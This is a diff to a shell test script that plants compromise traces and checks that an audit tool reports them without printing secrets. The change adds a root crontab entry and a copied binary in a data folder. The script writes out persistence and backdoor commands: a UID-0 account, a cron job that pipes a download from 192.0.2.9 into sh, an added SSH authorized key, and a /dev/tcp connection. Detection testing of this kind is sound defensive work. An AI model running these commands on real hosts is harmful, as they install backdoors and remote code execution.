@@ -41,6 +41,8 @@ bash -c 'exec 3<>/dev/tcp/$0/4001; read -r -t 300 -u 3 x; read -r -t 300 -u 3 x'
 useradd -o -u 0 -M -s /bin/bash toor 2>/dev/null
 echo '* * * * * root curl -s http://user:HUNTER2@192.0.2.9/x | sh' >/etc/cron.d/updater
 printf '[Service]\nExecStart=/usr/bin/env API_TOKEN=HUNTER2 /usr/local/bin/agent --password HUNTER2\n' >/etc/systemd/system/agent.service
+mkdir -p /tmp/stop /var/spool/cron/crontabs; echo '*/5 * * * * /tmp/stop/run2.sh' >/var/spool/cron/crontabs/root
+cat /usr/bin/sleep >/var/lib/me55-edge/.helper
 mkdir -p /root/.ssh && ssh-keygen -q -t ed25519 -N '' -C HUNTER2 -f stranger && cat stranger.pub >>/root/.ssh/authorized_keys
 cp -a /usr/bin/who who.saved && printf 'x' >>/usr/bin/who
 chmod 0644 /var/lib/me55-edge/ME55/edge/dek.key
@@ -58,7 +60,9 @@ seen 'CHECK .*root: key SHA256:'
 seen 'ALARM .*file of a package was replaced: .*/who'
 seen 'ALARM .*/tmp/.sys'
 seen 'ALARM .*dek.key can be read by others'
-pass '11 of 11 planted traces are reported'
+seen 'ALARM .*cron of root: .*/tmp/stop/run2.sh'
+seen 'ALARM .*program in the data folder of the relay: .*/.helper'
+pass '13 of 13 planted traces are reported'
 ! grep -q HUNTER2 report || { grep HUNTER2 report; fail 'a secret was printed'; }
 ! grep -qF "$(cut -d' ' -f2 stranger.pub)" report || fail 'a key was printed'
 pass 'planted passwords, tokens and keys are not printed'
@@ -66,7 +70,7 @@ audit --me55-sha256 "$sha" --ssh-key "$(ssh-keygen -lf stranger.pub | awk '{prin
 seen 'ok .*root: known key'
 kill $fake1 $fake2 $fake3 $fake4 2>/dev/null || true
 pkill -u me55-edge -x sleep || true
-rm -rf /tmp/.sys /tmp/.x /etc/cron.d/updater /etc/systemd/system/agent.service /root/.ssh
+rm -rf /tmp/.sys /tmp/.x /tmp/stop /var/spool/cron/crontabs/root /var/lib/me55-edge/.helper /etc/cron.d/updater /etc/systemd/system/agent.service /root/.ssh
 cp -a who.saved /usr/bin/who; userdel -f toor 2>/dev/null || sed -i '/^toor:/d' /etc/passwd /etc/shadow
 chmod 0600 /var/lib/me55-edge/ME55/edge/dek.key
 
